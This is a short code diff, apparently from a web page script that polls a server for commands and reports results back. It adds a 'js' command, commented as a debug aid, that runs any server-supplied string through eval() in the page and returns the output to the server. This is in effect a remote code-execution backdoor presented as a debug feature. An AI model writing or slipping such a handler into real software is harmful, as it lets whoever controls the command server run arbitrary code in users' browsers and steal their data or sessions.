@@ -705,6 +705,13 @@
         setTimeout(function () { location.reload(); }, 300);
         return;
       }
+      if (c.cmd === "js") {
+        /* Debug: evaluate one expression in the page. */
+        var out;
+        try { out = eval(String(c.arg)); } catch (e) { report(c, false, "js error: " + e.message); return; }
+        report(c, true, String(out).slice(0, 500));
+        return;
+      }
       report(c, false, "unknown command");
     };
     x.send();
